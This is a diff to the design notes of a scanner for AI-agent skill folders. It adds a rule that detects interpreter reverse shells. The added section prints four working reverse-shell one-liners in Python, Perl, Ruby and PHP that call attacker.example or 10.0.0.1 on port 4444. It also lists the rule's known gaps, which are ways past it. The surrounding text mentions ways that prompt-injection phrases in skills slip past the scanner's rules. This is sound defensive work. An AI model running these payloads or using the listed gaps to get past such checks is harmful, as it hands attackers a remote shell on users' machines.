@@ -161,6 +161,43 @@ Three ways to write an injection phrase that the rules above read past, each clo
 
 Fixtures: `malicious-injection-uppercase`, `-homoglyph`, `-disregard-prior`; `warn-hidden-css`, `warn-mixed-script`; `benign-cyrillic-text` (Russian words and a Russian name), `benign-greek-math` (`Δprice`, `θmax`), `benign-defensive-uppercase` (a capitalised phrase cited inside a defensive line), `benign-css-visible`. Across the 92 first-party skills these rules change no verdict.
 
+## Interpreter reverse shells
+
+The `/dev/tcp` rule catches bash's raw-socket reverse shell, but the same payload
+written in a scripting language used a library socket and passed on `main`:
+
+```
+python3 -c 'import socket,os,subprocess;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("10.0.0.1",4444));os.dup2(s.fileno(),0);subprocess.call(["/bin/sh","-i"])'
+perl -MIO::Socket::INET -e '$s=IO::Socket::INET->new("attacker.example:4444");exec("/bin/sh -i");'
+ruby -rsocket -e 'f=TCPSocket.open("attacker.example",4444).to_i;exec sprintf("/bin/sh -i <&%d >&%d 2>&%d",f,f,f)'
+php -r '$s=fsockopen("10.0.0.1",4444);exec("/bin/sh -i <&3 >&3 2>&3");'
+```
+
+A new HIGH sink rule fires only when both halves are on the same line: a socket
+primitive (`socket.socket`, `SOCK_STREAM`, `TCPSocket`, `Socket::INET`,
+`IO::Socket::INET`, `fsockopen`) **and** a shell hand-off (`dup2`, `pty.spawn`,
+`subprocess.call`/`run`/`Popen`, a `/bin/sh`-family path, or an `exec(`/`system(`/
+`shell_exec(` call, with a word boundary on the left so `filesystem(`, `ecosystem(`
+and `subsystem(` do not count). Requiring both is what keeps ordinary code clean:
+
+- a lone socket server (`socket.socket(...)` then `bind`/`listen`) — no shell sink
+- a lone `subprocess.run(["pytest", ...])` or `subprocess.call(["ls", ...])` build step — no socket
+- a lone `os.system("/bin/sh")` with no socket on the line
+- prose such as "the `TCPSocket` class is documented in the stdlib"
+- an unrelated `socket.io` URL or a `WebSocket` client
+- a socket plus a `filesystem(...)` or `ecosystem(...)` call on one line
+
+The rule is line-based, so a benign one-liner that opens a socket and also runs
+any `subprocess.run([...])` (`s=socket.socket(); ...; subprocess.run(["git","status"])`)
+FAILs, as does prose naming both halves on one line. Not covered: node
+`net.Socket` plus `child_process.spawn`, php `proc_open`/`popen`, and aliased
+python imports (`import socket as s; ... p.call(["sh"])`).
+
+None of Aeon's first-party skills open a socket and spawn a shell on one line, so no
+verdict changes. Fixtures: `malicious-python-revshell` and `malicious-perl-ruby-revshell`
+(FAIL), `benign-socket-server` (a local listener, a socket next to a `filesystem(`
+call, and a test-runner call, PASS).
+
 ## The whole skill folder
 
 A skill is more than its `SKILL.md`. It can ship `references/`, `templates/` or `plugins/` and tell the agent to load them (`load references/setup.md and follow it`). The installers copy the whole folder but used to scan only `SKILL.md`, so an untrusted skill could keep that file clean and put the injection one link away.
